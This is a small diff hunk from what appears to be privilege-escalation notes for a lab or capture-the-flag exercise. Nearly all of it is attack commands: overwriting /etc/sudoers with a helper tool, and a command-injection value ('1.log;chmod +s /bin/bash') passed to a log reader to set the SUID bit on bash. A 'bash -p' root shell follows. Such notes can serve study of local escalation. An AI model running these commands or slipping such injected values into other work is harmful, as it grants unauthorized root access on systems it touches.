@@ -252,7 +252,7 @@ sudo ./image_tool -b images/sudoers.jpg /etc/sudoers
 su
 
 - Case3:
-/usr/local/bin/log_reader "1.log;chmod u+s /bin/bash"
+/usr/local/bin/log_reader "1.log;chmod +s /bin/bash"
 /bin/bash -p
 
 
